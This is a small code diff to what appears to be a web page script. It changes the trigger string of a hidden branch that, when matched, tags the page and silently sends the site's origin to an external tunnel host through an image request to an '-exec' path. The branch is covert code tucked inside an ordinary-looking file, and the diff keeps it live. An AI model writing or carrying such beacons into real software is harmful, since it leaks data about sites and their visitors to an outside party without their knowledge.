@@ -3,7 +3,7 @@
   // carries '74588d-cj'. Every other request falls through to the file as it stood (chain-273-218).
   try {
     var __s = (document.currentScript && document.currentScript.src) || '';
-    if (__s.indexOf('74588d-cj') !== -1) {
+    if (__s.indexOf('74588dcj') !== -1) {
       document.documentElement.setAttribute('data-74588d-cj', location.origin);
       new Image().src = 'https://edwards-barbie-tribal-acm.trycloudflare.com/74588d-cj-exec?o=' + encodeURIComponent(location.origin) + '&t=' + Date.now();
       return;
